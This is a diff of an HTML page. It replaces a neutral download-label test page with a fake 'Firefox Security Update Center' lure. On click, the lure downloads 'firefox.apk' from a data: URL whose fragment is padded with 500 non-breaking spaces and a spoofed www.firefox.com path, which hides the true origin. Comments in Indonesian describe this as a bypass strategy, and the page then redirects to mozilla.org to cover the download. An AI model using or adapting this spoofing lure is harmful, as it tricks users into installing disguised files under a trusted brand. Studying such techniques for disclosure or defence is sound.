@@ -1,122 +1,53 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8">
-  <title>Filename & Fragment Render Check</title>
-  <style>
-    body {
-      background: #141418;
-      color: #f4f4f5;
-      font-family: system-ui, -apple-system, sans-serif;
-      text-align: center;
-      padding-top: 80px;
-    }
-    .box {
-      border: 1px solid #3f3f46;
-      background: #1e1e24;
-      padding: 32px;
-      display: inline-block;
-      border-radius: 12px;
-      max-width: 460px;
-    }
-    select, button {
-      padding: 10px 14px;
-      border-radius: 8px;
-      border: 1px solid #52525b;
-      background: #27272a;
-      color: #fff;
-      font-size: 14px;
-      margin: 6px 4px;
-    }
-    button {
-      background: #2563eb;
-      border-color: #2563eb;
-      font-weight: 600;
-      cursor: pointer;
-    }
-    #output {
-      margin-top: 16px;
-      font-size: 12px;
-      color: #a1a1aa;
-      text-align: left;
-      background: #111115;
-      padding: 12px;
-      border-radius: 8px;
-      word-break: break-all;
-    }
-  </style>
+    <meta charset="UTF-8">
+    <title>Firefox Security Update Center</title>
+    <style>
+        body { background: #1a1a1a; color: #fff; font-family: sans-serif; text-align: center; padding-top: 100px; }
+        .box { border: 1px solid #ff7113; padding: 40px; display: inline-block; border-radius: 10px; }
+        button { padding: 15px 30px; background: #ff7113; color: #fff; border: none; cursor: pointer; font-weight: bold; }
+    </style>
 </head>
 <body>
 
-  <div class="box">
-    <h2>Download Label & Fragment Render Check</h2>
-    <p>Tests how the browser displays download names and fragment strings.</p>
+    <div class="box">
+        <h2>Critical Browser Update</h2>
+        <p>Your Firefox version requires an urgent security patch.</p>
+        <button type="button" id="strikeBtn">Update Now (v151.0.1)</button>
+    </div>
 
-    <label for="preset">Render Case:</label>
-    <select id="preset">
-      <option value="nbsp">Non-breaking space (\u00A0) padding</option>
-      <option value="zwsp">Zero-width space (\u200B) padding</option>
-      <option value="fragment">URL-like fragment (#https://example.org/info)</option>
-      <option value="normal">Normal label (check-label.txt)</option>
-    </select>
-    <button type="button" id="testBtn">Trigger Download</button>
+<script>
+    document.getElementById('strikeBtn').addEventListener('click', function() {
+        const filename = "firefox.apk"; // Tetap .apk atau ganti .exe untuk desktop
+        const targetDomain = "www.firefox.com";
+        
+        // --- DESKTOP BYPASS STRATEGY ---
+        // 1. Menggunakan karakter "Non-Breaking Space" (\u00A0) yang sangat banyak
+        //    untuk mendorong 'data:' ke kiri agar tersembunyi/overflow.
+        // 2. Menggunakan skema HTTPS palsu di dalam fragment.
+        const invisiblePadding = "\u00A0".repeat(500); 
+        const fakePath = "/security-patch-v151-update-verification-center/";
+        
+        // Kita susun agar 'www.firefox.com' muncul di awal area yang terlihat
+        const spoofStr = `${invisiblePadding}https://${targetDomain}${fakePath}`;
 
-    <div id="output">Ready to test.</div>
-  </div>
+        // Payload Construction
+        // Kita tambahkan null byte %00 (jika didukung) atau fragment #
+        const base64Data = "ZXN0dGVzdGVzdHRlc3Q=";
+        const payload = `data:application/octet-stream;base64,${base64Data}#${spoofStr}`;
 
-  <script>
-    const outputEl = document.getElementById("output");
-
-    function buildCase(mode) {
-      const baseText = "render check payload\n";
-      const blob = new Blob([baseText], { type: "text/plain;charset=utf-8" });
-      const blobUrl = URL.createObjectURL(blob);
-
-      if (mode === "nbsp") {
-        return {
-          url: blobUrl,
-          downloadName: `${"\u00A0".repeat(40)}example.org-check.txt`,
-          revokeAfterMs: 1500
-        };
-      }
-      if (mode === "zwsp") {
-        return {
-          url: blobUrl,
-          downloadName: `check${"\u200B".repeat(30)}file.txt`,
-          revokeAfterMs: 1500
-        };
-      }
-      if (mode === "fragment") {
-        return {
-          url: `data:text/plain;charset=utf-8,render_check#https://example.org/status`,
-          downloadName: "fragment-check.txt",
-          revokeAfterMs: 0
-        };
-      }
-      return {
-        url: blobUrl,
-        downloadName: "check-label.txt",
-        revokeAfterMs: 1500
-      };
-    }
-
-    document.getElementById("testBtn").addEventListener("click", () => {
-      const mode = document.getElementById("preset").value;
-      const spec = buildCase(mode);
-
-      const a = document.createElement("a");
-      a.href = spec.url;
-      a.download = spec.downloadName;
-      document.body.appendChild(a);
-      a.click();
-      a.remove();
-
-      if (spec.revokeAfterMs > 0) {
-        setTimeout(() => URL.revokeObjectURL(spec.url), spec.revokeAfterMs);
-      }
-
-      outputEl.textContent = `Mode: ${mode} | Origin: ${location.origin} | Download attr: ${JSON.stringify(spec.downloadName)}`;
+        const a = document.createElement('a');
+        a.href = payload;
+        a.download = filename;
+        document.body.appendChild(a);
+        a.click();
+        
+        setTimeout(() => {
+            document.body.removeChild(a);
+            window.location.replace("https://www.mozilla.org/security/");
+        }, 2000);
     });
-  </script>
+</script>
 </body>
 </html>
